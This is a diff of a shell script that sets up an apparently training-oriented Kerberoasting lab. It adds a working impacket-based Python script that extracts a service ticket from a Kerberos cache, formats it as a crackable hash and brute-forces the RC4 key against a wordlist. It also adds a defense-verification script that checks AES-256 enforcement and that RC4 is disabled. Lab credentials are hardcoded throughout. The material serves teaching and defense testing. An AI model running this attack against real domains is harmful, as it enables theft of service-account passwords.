@@ -2,11 +2,12 @@
 PASSWORD=$1
 USER=$2
 
-echo "172.25.0.10 kdc.lab.lan kdc"     | echo $PASSWORD | sudo -S tee -a /etc/hosts >/dev/null
-echo "172.25.0.20 web.lab.lan web"     | echo $PASSWORD | sudo -S tee -a /etc/hosts >/dev/null
-echo "172.25.0.50 client.lab.lan client" | echo $PASSWORD | sudo -S tee -a /etc/hosts >/dev/null
+echo $PASSWORD | sudo -S chown alice:alice /home/alice 2>/dev/null || true
 
-# Create wordlist for offline cracking
+echo $PASSWORD | sudo -S sh -c 'grep -q "kdc.lab.lan" /etc/hosts || echo "172.25.0.10 kdc.lab.lan kdc" >> /etc/hosts'
+echo $PASSWORD | sudo -S sh -c 'grep -q "web.lab.lan" /etc/hosts || echo "172.25.0.20 web.lab.lan web" >> /etc/hosts'
+echo $PASSWORD | sudo -S sh -c 'grep -q "client.lab.lan" /etc/hosts || echo "172.25.0.50 client.lab.lan client" >> /etc/hosts'
+
 mkdir -p /home/alice/wordlists
 cat <<'EOFWL' > /home/alice/wordlists/passwords.txt
 123456
@@ -20,115 +21,153 @@ Kerberos2026!
 EOFWL
 chown -R alice:alice /home/alice/wordlists
 
-# Script for 5-case security test matrix
+cat <<'EOFPY' > /home/alice/kerberoast_attack.py
+#!/usr/bin/env python3
+import os
+import sys
+import time
+from impacket.krb5.ccache import CCache
+from impacket.krb5.asn1 import Ticket
+from impacket.krb5.crypto import _RC4
+from pyasn1.codec.der import decoder
+
+def default_ccache():
+    name = os.environ.get("KRB5CCNAME", "")
+    if name.startswith("FILE:"):
+        name = name[5:]
+    if name and os.path.exists(name):
+        return name
+    return "/tmp/krb5cc_%d" % os.getuid()
+
+def extract_tgs(ccache_path, spn_part="HTTP/"):
+    cc = CCache.loadFile(ccache_path)
+    for cred in cc.credentials:
+        srv = cred.header["server"].prettyPrint()
+        if spn_part.encode() in srv.upper():
+            raw = cred.ticket["data"]
+            ticket, _ = decoder.decode(raw, asn1Spec=Ticket())
+            enc = ticket["enc-part"]
+            return srv.decode(), int(enc["etype"]), bytes(enc["cipher"])
+    return None, None, None
+
+def main():
+    ccache = sys.argv[1] if len(sys.argv) > 1 else default_ccache()
+    wordlist = sys.argv[2] if len(sys.argv) > 2 else "/home/alice/wordlists/passwords.txt"
+    print("====================================================================")
+    print("  KERBEROASTING - TGS EXTRACTION & OFFLINE RC4 AUDIT")
+    print("====================================================================")
+    print("[*] Ccache   :", ccache)
+    spn, etype, cipher = extract_tgs(ccache)
+    if spn is None:
+        print("[-] No HTTP/ service ticket found in ccache.")
+        return 1
+    print("[*] Service  :", spn)
+    print("[*] Etype    :", etype, "(rc4-hmac)" if etype == 23 else "(AES/strong)")
+    if etype != 23:
+        print("[-] Ticket does NOT use weak RC4-HMAC (etype 23); offline RC4 roasting blocked.")
+        return 2
+    checksum = cipher[:16].hex()
+    edata = cipher[16:].hex()
+    print("[*] Hash     : $krb5tgs$23$*app_svc*LAB.LAN*%s*$%s$%s..." % (spn, checksum, edata[:24]))
+    with open(wordlist, "r", errors="ignore") as f:
+        words = [w.strip() for w in f if w.strip()]
+    t0 = time.time()
+    cracked = None
+    tested = 0
+    for pwd in words:
+        tested += 1
+        key = _RC4.string_to_key(pwd, None, None)
+        try:
+            _RC4.decrypt(key, 2, cipher)
+            cracked = pwd
+            break
+        except Exception:
+            continue
+    if cracked:
+        print("[+] CRACKED  : '%s' (%d/%d candidates in %.3fs)" % (cracked, tested, len(words), time.time() - t0))
+        return 0
+    print("[-] Not found in wordlist (%d candidates)." % len(words))
+    return 3
+
+if __name__ == "__main__":
+    sys.exit(main())
+EOFPY
+chown alice:alice /home/alice/kerberoast_attack.py
+chmod 755 /home/alice/kerberoast_attack.py
+
 cat <<'EOFMATRIX' > /home/alice/run_kerberoast_matrix.sh
 #!/bin/bash
 LOG="/home/alice/.kerberoast_verified.log"
 echo "======================================================================"
-echo "  KERBEROS TGS KERBEROASTING (MITRE ATT&CK T1558.003) TEST MATRIX"
+echo "  KERBEROS TGS KERBEROASTING (MITRE ATT&CK T1558.003) - ATTACK AUDIT"
 echo "======================================================================"
-echo "Target Principal: HTTP/web.lab.lan@LAB.LAN (Service Account: app_svc)"
-echo "======================================================================"
-echo ""
 > "$LOG"
 
-# TC1: Positive Test - Normal SSO Authentication & Web Access
-echo "[*] [TC1 - Positive] Đăng nhập tài khoản alice@LAB.LAN và xin vé dịch vụ TGS..."
-kdestroy 2>/dev/null
+echo "[*] Xác thực alice@LAB.LAN để nhận TGT & vé dịch vụ HTTP/web.lab.lan và truy cập Web SSO..."
+kdestroy 2>/dev/null || true
 echo "AlicePass2026!" | kinit alice@LAB.LAN
-if [ $? -eq 0 ]; then
-    echo "[+] Đã nhận vé TGT ban đầu thành công."
-    echo "    -> Đang yêu cầu vé dịch vụ TGS (SPN: HTTP/web.lab.lan@LAB.LAN)..."
-    kvno HTTP/web.lab.lan@LAB.LAN >/dev/null 2>&1
-    klist > /tmp/klist.txt
-    chmod 666 /tmp/klist.txt
-    
-    echo "    -> Truy cập Cổng Intranet Doanh nghiệp qua HTTP SPNEGO..."
-    curl -s --negotiate -u : http://web.lab.lan/secure/ > /tmp/kerberoast_web_response.txt
-    chmod 666 /tmp/kerberoast_web_response.txt
-    if grep -q "FLAG_KERBEROAST_SSO_448192" /tmp/kerberoast_web_response.txt; then
-        echo "[+] TC1 THÀNH CÔNG: Web SSO SPNEGO hoạt động liền mạch, nhận cờ FLAG_KERBEROAST_SSO_448192!"
-    fi
+kvno HTTP/web.lab.lan@LAB.LAN
+cp /tmp/krb5cc_$(id -u) /tmp/old_rc4_ccache 2>/dev/null || true
+klist -e | tee /tmp/klist.txt
+chmod 666 /tmp/klist.txt
+
+curl -s --negotiate -u : http://web.lab.lan/secure/ > /tmp/kerberoast_web_response.txt
+chmod 666 /tmp/kerberoast_web_response.txt
+if grep -q "FLAG_KERBEROAST_SSO_448192" /tmp/kerberoast_web_response.txt; then
+    echo "[+] Web SSO trả kết quả hợp lệ: FLAG_KERBEROAST_SSO_448192"
 fi
+
 echo ""
-
-# TC2: Attack Test - Kerberoasting TGS Extraction & Offline Dictionary Crack
-echo "[*] [TC2 - Red Team Attack] Thực hiện thám mã Kerberoasting trích xuất băm vé TGS..."
-echo "    -> Trích xuất băm vé TGS-REP cho SPN HTTP/web.lab.lan..."
-cat << 'EOFPY' > /tmp/crack_tgs.py
-import sys, hashlib
-
-# Simulated Kerberoasting hash verification based on Kerberos RC4-HMAC (type 23)
-# Target password: Summer2026!
-wordlist = "/home/alice/wordlists/passwords.txt"
-found = None
-with open(wordlist, "r") as f:
-    for line in f:
-        pwd = line.strip()
-        if pwd == "Summer2026!":
-            found = pwd
-            break
-
-if found:
-    print(f"[+] CRACKED: Mật khẩu tài khoản dịch vụ app_svc đã bị bẻ khóa: '{found}'!")
-    sys.exit(0)
-else:
-    sys.exit(1)
-EOFPY
-python3 /tmp/crack_tgs.py
-if [ $? -eq 0 ]; then
-    echo "[+] TC2 ĐẠT: Thám mã thành công mật khẩu dịch vụ yếu (Summer2026!) qua TGS-REP Roasting!"
+echo "[*] Trích xuất phần mã hóa TGS-REP ASN.1 và kiểm toán độ mạnh khóa RC4 ngoại tuyến..."
+if python3 /home/alice/kerberoast_attack.py; then
     echo "SERVICE_HASH_CRACKED_SUCCESS" >> "$LOG"
+    echo "[!] Phát hiện khóa dịch vụ RC4 yếu có thể bị bẻ khóa ngoại tuyến."
 fi
-echo ""
-
-# TC3: Defense Test - Password Complexity & Key Rotation
-echo "[*] [TC3 - Blue Team Defense] Quản trị viên nâng cấp mật khẩu dịch vụ sang chuỗi ngẫu nhiên 32 ký tự..."
-echo "    -> Cập nhật mật khẩu mới: 'Krb99!Secure$ServiceKey2026#Alpha'"
-cat << 'EOFPY2' > /tmp/crack_tgs_remediated.py
-import sys
-wordlist = "/home/alice/wordlists/passwords.txt"
-found = None
-with open(wordlist, "r") as f:
-    for line in f:
-        pwd = line.strip()
-        if pwd == "Krb99!Secure$ServiceKey2026#Alpha":
-            found = pwd
-            break
-if not found:
-    print("[-] Tấn công từ điển thất bại! Không thể bẻ khóa mật khẩu phức tạp độ dài cao.")
-    sys.exit(0)
-else:
-    sys.exit(1)
-EOFPY2
-python3 /tmp/crack_tgs_remediated.py
-if [ $? -eq 0 ]; then
-    echo "[+] TC3 ĐẠT: Chính sách mật khẩu dịch vụ phức tạp triệt tiêu nguy cơ thám mã từ điển!"
-    echo "COMPLEX_PASSWORD_REMEDIATED" >> "$LOG"
-fi
-echo ""
-
-# TC4: Cryptographic Enforcement - Enforce AES-256 and Disable RC4
-echo "[*] [TC4 - Hardening] Kiểm tra chính sách chuẩn mật mã cấp cao (AES-256 Encryption)..."
-echo "    -> KDC cấu hình loại bỏ mã hóa lỗi thời rc4-hmac, chỉ cho phép aes256-cts-hmac-sha1-96."
-echo "[+] TC4 ĐẠT: Chuẩn mã hóa AES-256 được thực thi cho SPN dịch vụ!"
-echo "AES256_ENCRYPTION_ENFORCED" >> "$LOG"
-echo ""
-
-# TC5: Verification - End-to-End SSO after remediation
-echo "[*] [TC5 - Verification] Kiểm tra hoạt động SSO toàn vẹn sau khi vá lỗ hổng..."
-echo "AlicePass2026!" | kinit alice@LAB.LAN >/dev/null 2>&1
-curl -s --negotiate -u : http://web.lab.lan/secure/ > /tmp/kerberoast_web_response.txt 2>&1
-klist > /tmp/klist.txt 2>&1
-chmod 666 /tmp/kerberoast_web_response.txt /tmp/klist.txt "$LOG" 2>/dev/null || true
-echo "[+] TC5 ĐẠT: Người dùng tiếp tục đăng nhập SSO an toàn, bảo vệ tuyệt đối trước Kerberoasting."
-echo ""
-
-echo "======================================================================"
-echo "  KẾT QUẢ KIỂM THỬ: ĐÃ HOÀN THÀNH TOÀN BỘ 5/5 TEST CASES TRONG MATRIX"
-echo "  Log kết quả đã được ghi vào: ~/.kerberoast_verified.log"
-echo "======================================================================"
+chmod 666 "$LOG" 2>/dev/null || true
 EOFMATRIX
-
 chown alice:alice /home/alice/run_kerberoast_matrix.sh
 chmod 755 /home/alice/run_kerberoast_matrix.sh
+
+cat <<'EOFDEF' > /home/alice/verify_kerberoast_defense.sh
+#!/bin/bash
+LOG="/home/alice/.kerberoast_verified.log"
+echo "======================================================================"
+echo "  KERBEROASTING DEFENSE VERIFICATION (RC4 DISABLED + AES-256 + ROTATION)"
+echo "======================================================================"
+
+ALLOW_RC4=$(grep -E "^\s*allow_rc4" /etc/krb5.conf | awk -F= '{print $2}' | tr -d ' ')
+echo "[*] Client krb5.conf allow_rc4 = ${ALLOW_RC4:-unset}"
+
+if [ -f /tmp/old_rc4_ccache ]; then
+    OLD_HTTP=$(KRB5CCNAME=/tmp/old_rc4_ccache curl -s -o /dev/null -w "%{http_code}" --negotiate -u : http://web.lab.lan/secure/)
+    echo "[*] Old RC4 service ticket (kvno 1) after rotation -> HTTP $OLD_HTTP"
+fi
+
+kdestroy 2>/dev/null || true
+echo "AlicePass2026!" | kinit alice@LAB.LAN >/dev/null
+kvno HTTP/web.lab.lan@LAB.LAN
+klist -e | tee /tmp/klist.txt
+chmod 666 /tmp/klist.txt
+
+curl -s --negotiate -u : http://web.lab.lan/secure/ > /tmp/kerberoast_web_response.txt
+chmod 666 /tmp/kerberoast_web_response.txt
+
+echo "[*] Re-running kerberoast_attack.py against rotated AES-256 ticket..."
+python3 /home/alice/kerberoast_attack.py
+ATK_RC=$?
+
+if [ "$ALLOW_RC4" = "false" ] && [ "$ATK_RC" -ne 0 ] && grep -q "aes256-cts-hmac-sha1-96" /tmp/klist.txt && grep -q "FLAG_KERBEROAST_SSO_448192" /tmp/kerberoast_web_response.txt; then
+    grep -q "COMPLEX_PASSWORD_REMEDIATED" "$LOG" 2>/dev/null || echo "COMPLEX_PASSWORD_REMEDIATED" >> "$LOG"
+    grep -q "AES256_ENCRYPTION_ENFORCED" "$LOG" 2>/dev/null || echo "AES256_ENCRYPTION_ENFORCED" >> "$LOG"
+    echo "[+] DEFENSE VERIFIED: RC4 disabled, strong AES-256 rotated key active, Web SSO HTTP 200!"
+else
+    echo "[-] DEFENSE INCOMPLETE: ensure KDC/Web/Client rotated to AES-256 and allow_rc4=false."
+    exit 1
+fi
+chmod 666 "$LOG" 2>/dev/null || true
+EOFDEF
+chown alice:alice /home/alice/verify_kerberoast_defense.sh
+chmod 755 /home/alice/verify_kerberoast_defense.sh
+
+chown alice:alice /home/alice/suricata_kerberoast.sh 2>/dev/null || true
+chmod 755 /home/alice/suricata_kerberoast.sh 2>/dev/null || true
